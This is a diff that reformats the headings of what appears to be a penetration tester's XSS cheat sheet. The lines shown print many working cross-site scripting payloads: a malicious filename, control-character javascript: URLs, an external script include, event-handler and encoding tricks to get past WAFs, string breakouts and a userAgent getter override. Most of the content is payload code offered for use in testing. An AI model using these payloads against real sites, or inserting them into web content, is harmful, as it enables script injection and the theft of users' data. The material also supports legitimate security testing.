@@ -1,5 +1,4 @@
-Linux filenames and uploads
-==============
+## Linux filenames and uploads
 This has been a trick I have used for years. When I am lazy, I find my trusty file
 ```html
 <img src=a onerror=prompt()>.pdf
@@ -9,8 +8,7 @@ Linux allows you to create this file. Windows, well they don't. Use this if you 
 touch "<img src=a onerror=prompt()>.pdf"
 ```
 
-Able to inject script, iframe, anchor but something is parsing your input?
-==============
+## Able to inject script, iframe, anchor but something is parsing your input?
 %0A,%1A,%0B,%1B,%0C,%1C,%0D,%1D,%0E,%1E,%0F,%1F may be able to help you
 ```html
 http://yourhost/blah?Parameter="><a href="%0F%1Fjavascript:prompt(123)">asdf
@@ -18,8 +16,7 @@ http://yourhost/blah?Parameter="><iframe src="%0F%1Fhttps://www.aswsec.com/"></i
 http://yourhost/blah?Parameter="><script src="%0B%1Fhttps://www.aswsec.com/pen-test/simple.js"></script>
 ```
 
-Did you break out of a tag and script, iframe, img, a, etc are all blocked by the WAF?
-==============
+## Did you break out of a tag and script, iframe, img, a, etc are all blocked by the WAF?
 
 Did they block onerror onload onclick? It is important to remember that the basic events work even with elements not part of html. Try something like this:
 ```html
@@ -46,8 +43,7 @@ Here you will find a great resource: https://html5sec.org/
 Here you will find more ideas:
 https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/XSS%20injection
 
-Don't forget the injection might not be a form tag but in the javascript.
-==============
+## Don't forget the injection might not be a form tag but in the javascript.
 ```html
 ";prompt(1);//
 
@@ -68,8 +64,7 @@ Sometimes you can't reconstruct but you can make the Javascript right
 ```
 Don't forget %0D%0A if you need a new line and it renders as a new line
 
-Obscure Breakout
-==============
+## Obscure Breakout
 If you copy the two alerts and paste into the Console of the web browser, execute and get NaN
 ```html
 EXTREMELY Useful if you can't use ; or // to escape your function calls. You may have to
@@ -92,37 +87,37 @@ That would render potentially
 ```html
 <a , onclick=prompt(123) , >asdf
 ```
-Event Handlers You Should Investigate to bypass WAF
-==============
+## Event Handlers You Should Investigate to bypass WAF
+
 https://www.w3.org/TR/html52/single-page.html
 
-When you can't use spaces
-==============
+## When you can't use spaces
+
 ```html
 <details/open/ontoggle=prompt(123)>
 ```
-When the text is forced UPPERCASE
-==============
+## When the text is forced UPPERCASE
+
 ```html
 <IMG SRC=1 ONERROR=&#X61;&#X6C;&#X65;&#X72;&#X74;(1)>
 ```
-Just for fun
-==============
+## Just for fun
+
 ```html
 <a/href="data:text/html;charset=utf-8,<script>alert(123)</script>">Just Interesting</a>
 ```
-Internet Explorer can be your friend
-==============
+## Internet Explorer can be your friend
+
 A lot of times you will notice that " or ' has become %22 or %27 in Chrome, Firefox, Opera etc. But did you try Internet Explorer. Many times you can get an Internet Explorer only XSS due to how the browser works.
 
-Interesting XSS
-==============
+## Interesting XSS
+
 ```html
 <xxxxxx onmouseover=confirm(/Mouse&nbsp;Test&nbsp;It/.source)>Example 123
 <img src=a onerror="self['prompt'](2)">
 ```
-Just a few things to remember
-==============
+## Just a few things to remember
+
 ```
 %3c -- <
 %3e -- >
@@ -142,7 +137,7 @@ Triple Encoding
 ```
 %25253c
 ```
-Override the getter for User Agent is pulled from browser vs header
+## Override the getter for User Agent is pulled from browser vs header
 ```javascript
 navigator.__defineGetter__('userAgent',function(){return '<details open ontoggle=prompt(\'asdf\')>'});navigator.userAgent
 ```
